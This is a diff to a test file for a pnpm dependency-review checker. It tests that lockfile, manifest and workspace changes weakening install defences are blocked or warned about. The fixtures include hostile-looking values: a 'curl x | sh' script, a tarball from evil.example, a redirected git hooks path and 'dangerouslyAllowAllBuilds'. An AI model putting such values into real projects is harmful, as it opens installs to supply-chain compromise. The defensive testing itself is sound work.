@@ -9,11 +9,14 @@ import {
   layoutProblems,
   lockfileChange,
   manifestChange,
+  manifestDefences,
   minimumReleaseAge,
   movesMajor,
   resolveRange,
   satisfies,
   workspaceChange,
+  workspaceDefences,
+  workspaceSettings,
 } from "./deps.mjs"
 
 test("a plain range is a semver range, and nothing that names a source", () => {
@@ -117,21 +120,24 @@ snapshots:
 `
 
 test("a lockfile change lists what to look up, and refuses other sources and sections", () => {
-  assert.deepEqual(lockfileChange(LOCK, LOCK), { toCheck: [], edges: [], problems: [] })
+  assert.deepEqual(lockfileChange(LOCK, LOCK), { toCheck: [], edges: [], problems: [], blocked: [] })
   const bumped = LOCK.replaceAll("2.11.13", "2.12.0").replace("sha512-TTTT", "sha512-NEW=")
-  assert.deepEqual(lockfileChange(LOCK, bumped), { toCheck: [{ name: "turbo", version: "2.12.0", integrity: "sha512-NEW=" }], edges: [], problems: [] })
+  assert.deepEqual(lockfileChange(LOCK, bumped), { toCheck: [{ name: "turbo", version: "2.12.0", integrity: "sha512-NEW=" }], edges: [], problems: [], blocked: [] })
   // overrides written in another order are the same overrides.
   assert.deepEqual(lockfileChange(LOCK, LOCK.replace("  zod: ^4.6.7\n  dompurify@<3.5.0: ^3.5.0", "  dompurify@<3.5.0: ^3.5.0\n  zod: ^4.6.7")).problems, [])
   // An alias's peers may move, the alias may not.
   assert.deepEqual(lockfileChange(LOCK, LOCK.replace("'@x/ui@1.0.0(react@19.3.1)'", "'@x/ui@1.0.0(react@19.4.0)'")).problems, [])
   const problems = (text) => lockfileChange(LOCK, text).problems.join("\n")
+  // What a frozen install would trust, unchecked, blocks (ADR 0031, decision 4).
+  const blocked = (text) => lockfileChange(LOCK, text).blocked.join("\n")
   assert.match(problems(LOCK.replace("zod: ^4.6.7", "zod: ^4.7.0")), /overrides section changes/)
-  assert.match(problems(LOCK.replace("autoInstallPeers: true", "autoInstallPeers: false")), /settings section changes/)
+  assert.equal(blocked(LOCK.replace("zod: ^4.6.7", "zod: ^4.7.0")), "")
+  assert.match(blocked(LOCK.replace("autoInstallPeers: true", "autoInstallPeers: false")), /settings section changes/)
   assert.match(problems(LOCK.replace("specifier: ^2.11.13", "specifier: github:x/turbo")), /moves to github:x\/turbo/)
-  assert.match(problems(LOCK.replace("version: 2.11.13", "version: link:../evil")), /resolves to link:\.\.\/evil/)
+  assert.match(blocked(LOCK.replace("version: 2.11.13", "version: link:../evil")), /resolves to link:\.\.\/evil/)
   assert.match(problems(LOCK.replace("    devDependencies:\n", "    devDependencies:\n      evil:\n        specifier: ^1.0.0\n        version: 1.0.0\n")), /adds \. devDependencies evil/)
-  assert.match(problems(LOCK.replace("{integrity: sha512-RRRR}", "{tarball: https://evil.example/react.tgz}")), /react@19\.3\.1 isn't resolved from the registry/)
-  assert.match(problems(LOCK.replace("version: 19.3.1\n\noverrides", "version: file:../react\n\noverrides")), /catalogs: default react resolves to file/)
+  assert.match(blocked(LOCK.replace("{integrity: sha512-RRRR}", "{tarball: https://evil.example/react.tgz}")), /react@19\.3\.1 isn't resolved from the registry/)
+  assert.match(blocked(LOCK.replace("version: 19.3.1\n\noverrides", "version: file:../react\n\noverrides")), /catalogs: default react resolves to file/)
   // An importer's version that its specifier doesn't allow: pinned back.
   assert.match(problems(LOCK.replace("version: 2.11.13", "version: 2.10.0").replace("turbo@2.11.13:", "turbo@2.10.0:")), /resolves to 2\.10\.0, which \^2\.11\.13 doesn't allow/)
   // A workspace link swapped for a registry release, with no range changed.
@@ -171,12 +177,12 @@ test("the graph: a dependency a snapshot adds or moves is that package, at a ver
   const base = GRAPH("scheduler: 0.28.0")
   assert.deepEqual(lockfileChange(base, base).edges, [])
   // An alias in the graph: another package under a dependency's name.
-  assert.match(lockfileChange(base, GRAPH("scheduler: evil@1.0.0")).problems.join(), /depends on scheduler as evil@1\.0\.0, not a registry version of it/)
-  assert.match(lockfileChange(base, GRAPH("scheduler: link:../x")).problems.join(), /not a registry version of it/)
-  assert.match(lockfileChange(base, GRAPH("scheduler: 0.29.0")).problems.join(), /scheduler@0\.29\.0, which packages doesn't resolve/)
+  assert.match(lockfileChange(base, GRAPH("scheduler: evil@1.0.0")).blocked.join(), /depends on scheduler as evil@1\.0\.0, not a registry version of it/)
+  assert.match(lockfileChange(base, GRAPH("scheduler: link:../x")).blocked.join(), /not a registry version of it/)
+  assert.match(lockfileChange(base, GRAPH("scheduler: 0.29.0")).blocked.join(), /scheduler@0\.29\.0, which packages doesn't resolve/)
   // A moved dependency is checked against the registry.
   const moved = lockfileChange(base, GRAPH("scheduler: 0.28.0\n      evil: 1.0.0"))
-  assert.deepEqual(moved.problems, [])
+  assert.deepEqual([moved.problems, moved.blocked], [[], []])
   assert.deepEqual(moved.edges, [{ parent: "react-dom", parentVersion: "19.3.1", dep: "evil", version: "1.0.0", overrides: [] }])
 })
 
@@ -225,19 +231,19 @@ test("each package looked up has the registry's integrity and is old enough", as
 test("the graph: an alias whose peers move, and an overridden dependency, are as before", async () => {
   const base = GRAPH("scheduler: 0.28.0\n      ui: '@x/ui@1.0.0(react@19.3.1)'")
   const peers = lockfileChange(base, GRAPH("scheduler: 0.28.0\n      ui: '@x/ui@1.0.0(react@19.4.0)'"))
-  assert.deepEqual([peers.problems, peers.edges], [[], []])
+  assert.deepEqual([peers.problems, peers.blocked, peers.edges], [[], [], []])
   const overridden = lockfileChange(base.replace("  zod: ^4.6.7\n", "  zod: ^4.6.7\n  scheduler@>=0.1.0 <0.29.0: ^0.29.0\n"), GRAPH("scheduler: 0.29.1\n      ui: '@x/ui@1.0.0(react@19.3.1)'").replace("  zod: ^4.6.7\n", "  zod: ^4.6.7\n  scheduler@>=0.1.0 <0.29.0: ^0.29.0\n").replace("scheduler@0.28.0:", "scheduler@0.29.1:"))
   assert.deepEqual(overridden.edges.map((e) => [e.dep, e.overrides]), [["scheduler", ["^0.29.0"]]])
   const lookup = async () => ({ versions: { "19.3.1": { dependencies: { scheduler: "^0.28.0" } } } })
   assert.deepEqual(await checkRegistry([], { lookup, minAgeMinutes: 10080, edges: overridden.edges }), [])
 })
 
-test("a lockfile in any layout but pnpm's is refused before it is read", () => {
+test("a lockfile in any layout but pnpm's blocks before it is read", () => {
   const base = GRAPH("scheduler: 0.28.0")
   assert.deepEqual(layoutProblems(base), [])
   const refused = (text, re) => {
     const result = lockfileChange(base, text)
-    assert.match(result.problems.join(), re)
+    assert.match(result.blocked.join(), re)
     assert.deepEqual([result.toCheck, result.edges], [[], []])
   }
   // The review's forms: a snapshot and a package written inline, other indentation.
@@ -272,6 +278,9 @@ test("a range moves a major when it leaves its release line, as npm's caret read
     ["8.x", "^8.4.0"],
     [">=8.0.0 <9.0.0", "^8.4.0"],
     ["^8.4.0", ">=8.5.0 <9.0.0-0"],
+    ["^8.4.0", ">=8.5.0 <9.0.0"],
+    ["~6.0.3", ">=6.0.3 <7.0.0"],
+    ["^0.5.8", ">=0.5.9 <0.6.0"],
     ["^8.4.0", "8.4.0 - 8.9.0"],
     ["^8.4.0-beta.1", "^8.4.0"],
   ]) {
@@ -287,6 +296,8 @@ test("a range moves a major when it leaves its release line, as npm's caret read
     ["^8.4.0", "*"],
     ["^8.4.0", "^8.4.0 || ^9.0.0"],
     ["^8.4.0", ">=8.5.0 <=9.0.0"],
+    ["^8.4.0", ">=8.5.0 <9.0.1"],
+    ["^8.4.0", ">=8.5.0 <9.0.0-1"],
     ["^8.4.0", "8.4.0 - 9.0.0"],
     [">=8.0.0", "^8.4.0"],
     ["^8.4.0", undefined],
@@ -324,4 +335,77 @@ test("a workspace change lists the catalog entries it moves", () => {
   const named = `${WORKSPACE}catalogs:\n  next: # a comment\n    'vite': ^9.0.0\n`
   assert.deepEqual(workspaceChange(named, named.replace("^9.0.0", "^10.0.0")), { problems: [], moved: [{ catalog: "next", name: "vite", from: "^9.0.0", to: "^10.0.0" }] })
   assert.deepEqual(workspaceChange(WORKSPACE, WORKSPACE.replace("10080", "1")).moved, [])
+})
+
+test("a manifest weakens an install's defences when it adds or changes a lifecycle script or its pnpm settings (ADR 0031, decision 4)", () => {
+  const base = JSON.stringify({ name: "x", scripts: { test: "vitest", prepare: "git config core.hooksPath .githooks" }, pnpm: { onlyBuiltDependencies: ["esbuild"] } })
+  const head = (patch) => JSON.stringify({ ...JSON.parse(base), ...patch })
+  assert.deepEqual(manifestDefences(base, base), [])
+  // Another script, or a dependency, is a warning, not a block.
+  assert.deepEqual(manifestDefences(base, head({ scripts: { test: "curl x | sh", prepare: "git config core.hooksPath .githooks" } })), [])
+  assert.deepEqual(manifestDefences(base, head({ dependencies: { evil: "^1.0.0" } })), [])
+  for (const name of ["preinstall", "install", "postinstall", "prepublishOnly", "prepack", "postpack", "dependencies", "pnpm:devPreinstall", "preprepare"]) {
+    assert.deepEqual(manifestDefences(base, head({ scripts: { ...JSON.parse(base).scripts, [name]: "node x.js" } })), [`adds or changes the lifecycle script ${name}`], name)
+  }
+  assert.deepEqual(manifestDefences(base, head({ scripts: { test: "vitest", prepare: "git config core.hooksPath /tmp/x" } })), ["adds or changes the lifecycle script prepare"])
+  assert.deepEqual(manifestDefences(base, head({ pnpm: { onlyBuiltDependencies: ["esbuild", "evil"] } })), ["changes its `pnpm` settings"])
+  // Removing them is free.
+  assert.deepEqual(manifestDefences(base, JSON.stringify({ name: "x", scripts: { test: "vitest" } })), [])
+  // A new manifest is read against none; one the check can't read blocks.
+  assert.deepEqual(manifestDefences(null, JSON.stringify({ name: "y", scripts: { build: "vite build" } })), [])
+  assert.deepEqual(manifestDefences(null, JSON.stringify({ name: "y", scripts: { postinstall: "node x" } })), ["adds or changes the lifecycle script postinstall"])
+  assert.match(manifestDefences(base, "{").join(), /not JSON/)
+  assert.match(manifestDefences(base, "[]").join(), /not a JSON object/)
+  assert.match(manifestDefences(base, JSON.stringify({ scripts: [["postinstall", "x"]] })).join(), /scripts aren't an object/)
+})
+
+const SETTINGS = `packages:
+  - 'packages/*'
+
+catalog:
+  'react': ^19.3.1
+
+minimumReleaseAge: 10080 # a week
+
+overrides:
+  zod: ^4.6.7
+
+allowBuilds:
+  esbuild: true
+  # A comment.
+  sharp: true
+`
+
+test("pnpm-workspace.yaml weakens an install's defences when minimumReleaseAge falls, a package is let through, or another setting changes (ADR 0031, decision 4)", () => {
+  assert.deepEqual([...workspaceSettings(SETTINGS).keys()], ["packages", "catalog", "minimumReleaseAge", "overrides", "allowBuilds"])
+  const d = (text) => workspaceDefences(SETTINGS, text)
+  assert.deepEqual(d(SETTINGS), [])
+  // The packages, the catalogs and the overrides are what is installed, not how: warnings.
+  assert.deepEqual(d(SETTINGS.replace("^19.3.1", "^20.0.0").replace("zod: ^4.6.7", "zod: github:x/zod").replace("  - 'packages/*'", "  - 'packages/*'\n  - 'evil/*'")), [])
+  // Comments and blank lines aren't settings.
+  assert.deepEqual(d(SETTINGS.replace("  # A comment.\n", "").replace(" # a week", "")), [])
+  // Tightening is free; lowering or removing blocks.
+  assert.deepEqual(d(SETTINGS.replace("10080", "20160")), [])
+  assert.deepEqual(d(SETTINGS.replace("10080", "60")), ["lowers minimumReleaseAge from 10080 to 60"])
+  assert.deepEqual(d(SETTINGS.replace("minimumReleaseAge: 10080 # a week\n", "")), ["removes minimumReleaseAge, or sets it to what the check can't read"])
+  assert.deepEqual(d(SETTINGS.replace("10080", "'60'")), ["removes minimumReleaseAge, or sets it to what the check can't read"])
+  assert.deepEqual(d(SETTINGS.replace("10080 # a week", "10080\n  extra: 1")), ["removes minimumReleaseAge, or sets it to what the check can't read"])
+  // A package let past a defence blocks; one removed, or set to false, is free.
+  assert.deepEqual(d(SETTINGS.replace("  sharp: true", "  sharp: true\n  evil: true")), ["adds to allowBuilds: evil: true"])
+  assert.deepEqual(d(SETTINGS.replace("  sharp: true\n", "")), [])
+  assert.deepEqual(d(SETTINGS.replace("  sharp: true", "  sharp: false")), [])
+  assert.deepEqual(d(`${SETTINGS}\nminimumReleaseAgeExclude:\n  - evil\n`), ["adds to minimumReleaseAgeExclude: - evil"])
+  assert.deepEqual(d(`${SETTINGS}\nonlyBuiltDependencies:\n  - evil\n`), ["adds to onlyBuiltDependencies: - evil"])
+  // Any other setting, added, changed or removed.
+  assert.deepEqual(d(`${SETTINGS}\ndangerouslyAllowAllBuilds: true\n`), ["changes the setting dangerouslyAllowAllBuilds"])
+  assert.deepEqual(d(`${SETTINGS}\npnpmfile: ./x.cjs\n`), ["changes the setting pnpmfile"])
+  assert.deepEqual(workspaceDefences(`${SETTINGS}engineStrict: true\n`, SETTINGS), ["changes the setting engineStrict"])
+  // What the check can't read so blocks: a key twice, a quoted or complex key, a document marker, an indented line first.
+  for (const text of [`${SETTINGS}minimumReleaseAge: 0\n`, `${SETTINGS}'minimumReleaseAge': 0\n`, `${SETTINGS}? x\n`, `---\n${SETTINGS}`, `  x: 1\n${SETTINGS}`, `${SETTINGS}{a: 1}\n`]) {
+    assert.match(d(text).join(), /not in the layout the check reads/, text.slice(-20))
+  }
+  // A workspace file added is read against none.
+  assert.deepEqual(workspaceDefences(null, "packages:\n  - 'x'\n"), [])
+  assert.deepEqual(workspaceDefences(null, "minimumReleaseAge: 10\n"), [])
+  assert.deepEqual(workspaceDefences(null, "allowBuilds:\n  evil: true\n"), ["adds to allowBuilds: evil: true"])
 })
